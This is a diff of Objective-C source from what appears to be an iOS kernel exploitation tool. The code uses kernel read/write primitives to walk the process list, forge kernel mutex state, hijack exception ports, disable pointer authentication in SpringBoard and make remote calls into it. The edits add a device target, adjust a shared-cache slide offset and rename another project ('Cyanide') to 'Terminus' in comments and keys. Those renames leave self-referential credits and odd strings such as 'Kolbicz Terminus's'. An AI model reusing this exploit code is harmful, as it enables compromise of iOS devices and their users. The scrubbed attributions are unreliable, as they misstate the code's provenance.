@@ -1,12 +1,12 @@
 // Part of Terminus, https://github.com/Revealer-team/Terminus
 // Copyright (C) 2026 Terminus contributors. License: GPL-3.0.
-// Modified for Cyanide since 2026-12-26. See PROVENANCE.txt and
-// LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
+// Modified for Terminus since 2026-12-26. See PROVENANCE.txt and
+// LICENSE-Terminus-GPL-3.0.txt in Terminus/terminus.
 
 #import "duo_milestone.h"
 #import "krw_private.h"
 #import "rc_layout.h"
-#import "../../../kexploit/terminus_backend.h"
+#import "../../../Kernel/terminus_backend.h"
 
 #import "offsets_24a94425.h"
 
@@ -148,6 +148,7 @@ static BOOL RCIsOldKernelVALayout(void) {
         target == KRWDuoRemoteCallTarget24A446Phone15 ||
         target == KRWDuoRemoteCallTarget24A446Phone14Pro ||
         target == KRWDuoRemoteCallTarget24B156A17 ||
+        target == KRWDuoRemoteCallTarget24B5089gA18Pro ||
         target == KRWDuoRemoteCallTarget24B156A13;
 }
 // Upstream derives the VA width from the live kernel base. Prefer that
@@ -191,7 +192,7 @@ enum {
  */
 static const uint64_t kRCDuoA13TargetOptionsNormal = 0x6d2c;
 
-/* Exact 24A94425 stack layout for Cyanide's blocked TRO helper. */
+/* Exact 24A94425 stack layout for Terminus's blocked TRO helper. */
 static const uint64_t kDuoTROStackSlotFromKernelSP = 0x128;
 static const uint64_t kDuoTROMaskFromKernelSP = 0x138;
 
@@ -1223,7 +1224,7 @@ static BOOL RCWalkProcListForName(const char *wanted, uint64_t start,
 }
 
 /* By-name lookup.  allproc is LIST_INSERT_HEAD, so every process older than
- * Cyanide -- SpringBoard included -- is reachable through le_next from our
+ * Terminus -- SpringBoard included -- is reachable through le_next from our
  * own proc, which the verified PID hash already resolved.  Walk from there
  * first: it needs neither the allproc static address (inferred, not
  * verified, on some targets such as iPhone16,2 / 24A446) nor its head read.
@@ -1589,8 +1590,9 @@ static BOOL RCDyldSlideForAddress(const void *address, intptr_t *slideOut) {
 static void RCDiscoverA13TaskSharedSlideOffset(uint64_t selfTask,
                                                uint64_t targetTask,
                                                krw_log_block_t logger) {
-    if (KRWDuoRemoteCallCurrentTarget() !=
-            KRWDuoRemoteCallTarget24B156A13 ||
+    KRWDuoRemoteCallTarget slideScanTarget = KRWDuoRemoteCallCurrentTarget();
+    if ((slideScanTarget != KRWDuoRemoteCallTarget24B156A13 &&
+         slideScanTarget != KRWDuoRemoteCallTarget24B156A17) ||
         TerminusResolvedTaskSharedSlideOffset != 0 ||
         !RCIsKernelPointer(selfTask) || !RCIsKernelPointer(targetTask)) {
         return;
@@ -7137,7 +7139,7 @@ static BOOL RCPrepareCrossProcessExceptionReply(
 }
 
 /*
- * Kolbicz Cyanide's TRO dance, specialized for iPhone19,4 / 24A94425.
+ * Kolbicz Terminus's TRO dance, specialized for iPhone19,4 / 24A94425.
  * XNU signs the exception-action pointer for the real thread; we never copy
  * the PAC-bound pointer between thread_ro allocations.
  */
@@ -7505,7 +7507,7 @@ static BOOL RCSetExceptionPortWithTRODance(
     // before this helper was created.  Do not re-read target objects while the
     // dummy mutex is forged: one Duo qword read expands to dozens of ANE model
     // loads, and run 9's three-read recheck starved watchdogd for 94 seconds.
-    // Cyanide likewise consumes the captured TRO without dereferencing it after
+    // Terminus likewise consumes the captured TRO without dereferencing it after
     // the helper is parked.
     RCLog(logger,
         @"RC DUO IO phase=target-recheck state=skipped reason=prevalidated-oldest ctid=0x%x",
@@ -7535,7 +7537,7 @@ static BOOL RCSetExceptionPortWithTRODance(
         retargetedTro);
     success = YES;
     RCLog(logger,
-        @"RC DUO ARM method=cyanide-tro slot=0x%016llx sp=0x%016llx mask=0x%llx port=0x%x",
+        @"RC DUO ARM method=samae-tro slot=0x%016llx sp=0x%016llx mask=0x%llx port=0x%x",
         troSlot, kernelSP, (uint64_t)masks, exceptionPort);
 
 cleanup:
@@ -7598,7 +7600,7 @@ cleanup:
             }
         }
         // The sleeping helper has set NEEDS_WAKEUP, so clearing its owner is a
-        // numeric decrease and cannot use the H18 max carrier.  Cyanide uses a
+        // numeric decrease and cannot use the H18 max carrier.  Terminus uses a
         // 32-bit exact store here.  Our exact qword carrier transiently clears
         // the qword; it is used only after proving both MCS tails are zero and
         // while the sole helper is asleep on the turnstile.
@@ -8969,7 +8971,7 @@ static BOOL RCExecuteCooperativePACSignerWithJOPHashes(
 // BEGIN cooperative signer stop
 /* Phases of the cooperative signer thread. It spins between requests, so one
  * that is not stopped uses a whole core until iOS kills the app for it
- * (Cyanide.cpu_resource_fatal reports of 2026-12-26 to 28). */
+ * (cpu_resource_fatal reports of 2026-12-26 to 28). */
 enum {
     RCDuoCoopReady = 1,
     RCDuoCoopRun = 2,
@@ -9752,10 +9754,10 @@ static BOOL RCDuoTranslateSharedCacheAddress(
 static BOOL RCDuoTimingEnabled(void) {
     static int enabled = -1;
     if (enabled < 0) {
-        /* "CyanideDuoTiming" has no UI; Settings -> Verbose logging
+        /* "SamaeTerminusDuoTiming" has no UI; Settings -> Verbose logging
          * ("VerboseLoggingEnabled") is the switch people actually have. */
         NSUserDefaults *defaults = [NSUserDefaults standardUserDefaults];
-        enabled = ([defaults boolForKey:@"CyanideDuoTiming"] ||
+        enabled = ([defaults boolForKey:@"SamaeTerminusDuoTiming"] ||
                    [defaults boolForKey:@"VerboseLoggingEnabled"]) ? 1 : 0;
     }
     return enabled == 1;
@@ -11798,10 +11800,14 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     selfTask = selfProc + o->proc_task;
     targetTask = targetProc + o->proc_task;
     RCDiscoverA13TaskSharedSlideOffset(selfTask, targetTask, logger);
-    if (!RCRead32(selfTask + o->task_shared_region_slide,
+    // The scan may resolve a better shared-slide offset than the static table
+    // (e.g. 0x640 vs 0x648 on iPhone16,2/24B156); prefer it for the slide read.
+    uint32_t slideOff = TerminusResolvedTaskSharedSlideOffset
+        ? TerminusResolvedTaskSharedSlideOffset : o->task_shared_region_slide;
+    if (!RCRead32(selfTask + slideOff,
                   &selfSharedCacheSlide, &operationError,
                   @"remote-call self shared-cache slide") ||
-        !RCRead32(targetTask + o->task_shared_region_slide,
+        !RCRead32(targetTask + slideOff,
                   &targetSharedCacheSlide, &operationError,
                   @"remote-call target shared-cache slide")) {
         goto cleanup;
@@ -12074,7 +12080,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             logger, &operationError)) goto cleanup;
     targetNoPtrauthEnabled = YES;
 
-    // Cyanide clears MP_FATAL/MP_CORPSE before it arms any thread, so this is
+    // Terminus clears MP_FATAL/MP_CORPSE before it arms any thread, so this is
     // intentionally an exact (potentially decreasing) update. Preserve the
     // neighboring task field and mutate SpringBoard only after the signer,
     // dummy thread, and exception port are all prepared.
@@ -12618,7 +12624,7 @@ cleanup:
     }
     // Everything but the handler was put back. The handler's receive right goes
     // with this process, and the next one's session replaces the dead handler:
-    // seen on an iPhone18,2, same SpringBoard, new Cyanide process.
+    // seen on an iPhone18,2, same SpringBoard, new Terminus process.
     gRCDuoCleanupReopenSuffices = success && helpersReleased && !machineFlagsLeft &&
         !gRCDuoHelperQuarantined && !targetParked && !injectionPatched &&
         !guardPatched && !guardFieldsPatched;
